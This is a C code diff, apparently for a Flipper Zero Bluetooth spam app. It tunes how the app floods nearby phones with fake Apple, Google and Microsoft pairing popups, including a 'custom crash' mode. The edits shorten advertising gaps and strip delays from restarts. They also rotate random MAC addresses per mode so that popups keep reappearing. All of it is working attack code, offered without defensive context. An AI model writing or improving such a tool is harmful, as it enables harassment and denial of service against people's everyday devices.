@@ -108,10 +108,10 @@ static const SpamMode modes[SPAM_MODE_COUNT] = {
     {"AirTag Hermes",         ModeProximityPair,    PP_AIRTAG_HERMES,     0x05},
     {"PP Random",             ModeProximityPair,    0xFFFF,               0x07},
     /* Nearby Action - banner popup, 30m+ range, MAC locked */
-    {"Vision Pro",            ModeNearbyAction,     NA_VISION_PRO,        0xC0},
+    {"Vision Pro",            ModeNearbyAction,     NA_VISION_PRO,        0xC1},
     {"Apple Watch",           ModeNearbyAction,     NA_APPLE_WATCH,       0xC0},
     {"Transfer Number",       ModeNearbyAction,     NA_TRANSFER_NUMBER,   0xC0},
-    {"HomePod Setup",         ModeNearbyAction,     NA_HOMEPOD_SETUP,     0xC0},
+    {"HomePod Setup",         ModeNearbyAction,     NA_HOMEPOD_SETUP,     0xC1},
     {"Setup New iPhone",      ModeNearbyAction,     NA_SETUP_IPHONE,      0xC0},
     {"AppleTV Connect",       ModeNearbyAction,     NA_APPLETV_CONNECT,   0xC0},
     {"Join This AppleTV?",    ModeNearbyAction,     NA_APPLETV_JOIN,      0xC0},
@@ -164,7 +164,7 @@ static const char* intensity_labels[INTENSITY_COUNT] = {
     "SOFT", "NORMAL", "HARD", "TURBO", "INSANE", "MAXIMUM"};
 /* Gap between beacon cycles in ms.
  * Reference uses 20/50/100/200/500. We go lower. */
-static const uint16_t intensity_ms[INTENSITY_COUNT] = {200, 100, 50, 20, 10, 5};
+static const uint16_t intensity_ms[INTENSITY_COUNT] = {200, 100, 50, 30, 15, 8};
 
 static const struct {
     const char* label;
@@ -507,6 +507,26 @@ static uint8_t payload_build(uint8_t mode_index, uint8_t* out) {
     }
 }
 
+static uint32_t mode_hold_ms(ModeKind kind) {
+    switch(kind) {
+    case ModeProximityPair:  return 1200;
+    case ModeNearbyAction:   return 700;
+    case ModeComboVisionPro: return 800;
+    case ModeCustomCrash:    return 600;
+    case ModeAirDrop:        return 500;
+    case ModeHandoff:        return 500;
+    case ModeAirplayTarget:  return 450;
+    case ModeTethering:      return 450;
+    case ModeFastPair:       return 300;
+    case ModeEasySetup:      return 300;
+    case ModeSwiftPair:      return 250;
+    case ModeNameFlood:      return 200;
+    case ModeFindMy:         return 350;
+    case ModeSink:           return 150;
+    default:                 return 400;
+    }
+}
+
 /* ---------- state ---------- */
 
 typedef struct {
@@ -670,12 +690,13 @@ static void make_random_address(uint8_t* addr) {
  * 3. We want to inject a burst
  * This eliminates the crash on high speed. */
 
-/* Hard restart: full stop + reconfig + start. Use sparingly. */
+/* Hard restart: full stop + reconfig + start.
+ * No furi_delay_ms - that kills throughput on fast modes.
+ * Retry without delay, just re-call. */
 static bool beacon_hard_restart(GapExtraBeaconConfig* cfg, const uint8_t* packet, uint8_t len) {
     furi_hal_bt_extra_beacon_stop();
-    furi_delay_ms(1);
     if(!furi_hal_bt_extra_beacon_set_config(cfg)) {
-        furi_delay_ms(2);
+        /* Single retry, no delay - just re-call immediately */
         if(!furi_hal_bt_extra_beacon_set_config(cfg)) return false;
     }
     if(!furi_hal_bt_extra_beacon_set_data(packet, len)) return false;
@@ -691,26 +712,25 @@ static int32_t spam_thread(void* ctx) {
     bool     beacon_on    = false;
     uint8_t  prev_mode    = 0xFF;
     uint8_t  prev_power   = 0xFF;
-    uint8_t  prev_gap     = 0xFF;
+    uint16_t prev_gap     = 0xFFFF;
 
     while(app->running) {
+        /* Read shared state once per loop iteration */
+        furi_mutex_acquire(app->mutex, FuriWaitForever);
+        uint8_t mode      = app->mode;
+        uint8_t power     = app->power;
         uint8_t intensity = app->intensity;
+        furi_mutex_release(app->mutex);
+        if(mode >= SPAM_MODE_COUNT)    mode = 0;
+        if(power >= POWER_COUNT)       power = 0;
         if(intensity >= INTENSITY_COUNT) intensity = 0;
         uint16_t gap = intensity_ms[intensity];
 
-        furi_mutex_acquire(app->mutex, FuriWaitForever);
-        uint8_t mode  = app->mode;
-        uint8_t power = app->power;
-        furi_mutex_release(app->mutex);
-        if(mode >= SPAM_MODE_COUNT) mode = 0;
-        if(power >= POWER_COUNT)    power = 0;
-
         uint32_t now = furi_get_tick();
-        bool mode_changed  = (mode != prev_mode);
+        bool mode_changed   = (mode != prev_mode);
         bool config_changed = (power != prev_power || gap != prev_gap);
-        bool hold_expired  = (now >= hold_at);
+        bool hold_expired   = (now >= hold_at);
 
-        /* Decide what to do */
         if(!beacon_on) {
             /* Cold start */
             make_random_address(cfg.address);
@@ -721,31 +741,18 @@ static int32_t spam_thread(void* ctx) {
             cfg.max_adv_interval_ms = gap + (gap >> 1);
             len = payload_build(mode, packet);
             beacon_on = beacon_hard_restart(&cfg, packet, len);
+            prev_mode  = mode;
+            prev_power = power;
+            prev_gap   = gap;
+            hold_at = now + mode_hold_ms(modes[mode].kind);
             if(beacon_on) {
                 furi_mutex_acquire(app->mutex, FuriWaitForever);
                 app->sent++;
                 furi_mutex_release(app->mutex);
             }
-            prev_mode  = mode;
-            prev_power = power;
-            prev_gap   = gap;
-            /* Set hold: new MAC next time hold expires */
-            uint32_t hold = 600;
-            switch(modes[mode].kind) {
-            case ModeProximityPair:  hold = 1200; break;
-            case ModeNearbyAction:   hold = 900;  break;
-            case ModeComboVisionPro: hold = 1000; break;
-            case ModeCustomCrash:    hold = 800;  break;
-            case ModeAirDrop:        hold = 700;  break;
-            case ModeHandoff:        hold = 700;  break;
-            case ModeAirplayTarget:  hold = 600;  break;
-            case ModeTethering:      hold = 600;  break;
-            default:                 hold = 400;  break;
-            }
-            hold_at = now + hold;
 
-        } else if(mode_changed) {
-            /* Mode switch: hard restart with new MAC + new packet */
+        } else if(mode_changed || config_changed || hold_expired) {
+            /* Any reason to restart: new MAC + new payload */
             make_random_address(cfg.address);
             cfg.adv_power_level     = powers[power].level;
             cfg.min_adv_interval_ms = gap;
@@ -755,50 +762,7 @@ static int32_t spam_thread(void* ctx) {
             prev_mode  = mode;
             prev_power = power;
             prev_gap   = gap;
-            hold_at = now + 600;
-            if(beacon_on) {
-                furi_mutex_acquire(app->mutex, FuriWaitForever);
-                app->sent++;
-                furi_mutex_release(app->mutex);
-            }
-
-        } else if(config_changed) {
-            /* Power or speed changed: hard restart */
-            cfg.adv_power_level     = powers[power].level;
-            cfg.min_adv_interval_ms = gap;
-            cfg.max_adv_interval_ms = gap + (gap >> 1);
-            beacon_on = beacon_hard_restart(&cfg, packet, len);
-            prev_power = power;
-            prev_gap   = gap;
-            if(beacon_on) {
-                furi_mutex_acquire(app->mutex, FuriWaitForever);
-                app->sent++;
-                furi_mutex_release(app->mutex);
-            }
-
-        } else if(hold_expired) {
-            /* Hold expired: new MAC + new payload = new "device" appearance.
-             * This is what makes popups appear repeatedly, not just once.
-             * Hard restart is needed because MAC changed. */
-            make_random_address(cfg.address);
-            len = payload_build(mode, packet);
-            cfg.min_adv_interval_ms = gap;
-            cfg.max_adv_interval_ms = gap + (gap >> 1);
-            beacon_on = beacon_hard_restart(&cfg, packet, len);
-            /* Recalculate hold */
-            uint32_t hold = 600;
-            switch(modes[mode].kind) {
-            case ModeProximityPair:  hold = 1200; break;
-            case ModeNearbyAction:   hold = 900;  break;
-            case ModeComboVisionPro: hold = 1000; break;
-            case ModeCustomCrash:    hold = 800;  break;
-            case ModeAirDrop:        hold = 700;  break;
-            case ModeHandoff:        hold = 700;  break;
-            case ModeAirplayTarget:  hold = 600;  break;
-            case ModeTethering:      hold = 600;  break;
-            default:                 hold = 400;  break;
-            }
-            hold_at = now + hold;
+            hold_at = now + mode_hold_ms(modes[mode].kind);
             if(beacon_on) {
                 furi_mutex_acquire(app->mutex, FuriWaitForever);
                 app->sent++;
@@ -806,21 +770,19 @@ static int32_t spam_thread(void* ctx) {
             }
 
         } else {
-            /* Beacon running, same mode, same config, hold not expired.
-             * Hardware is broadcasting. Just count it and wait.
-             * No stop/start = no crash on high speed. */
+            /* Beacon running, nothing changed. Hardware is broadcasting.
+             * Just count and sleep. Zero stop/start calls. */
             furi_mutex_acquire(app->mutex, FuriWaitForever);
             app->sent++;
             furi_mutex_release(app->mutex);
         }
 
-        /* Sleep until next check. On fast speeds this is 5-20ms.
-         * The hardware advertises on its own at adv_interval during this sleep.
-         * We only wake up to check hold/mode/config. */
+        /* Sleep until hold expires or at most one gap period.
+         * Hardware advertises on its own during sleep. */
         uint32_t sleep_ms = hold_at - furi_get_tick();
         if(sleep_ms > gap) sleep_ms = gap;
-        if(sleep_ms == 0) sleep_ms = 1;
-        furi_thread_flags_wait(1, FuriFlagWaitAny, (uint32_t)sleep_ms);
+        if(sleep_ms < 1) sleep_ms = 1;
+        furi_thread_flags_wait(1, FuriFlagWaitAny, sleep_ms);
     }
 
     if(beacon_on) furi_hal_bt_extra_beacon_stop();
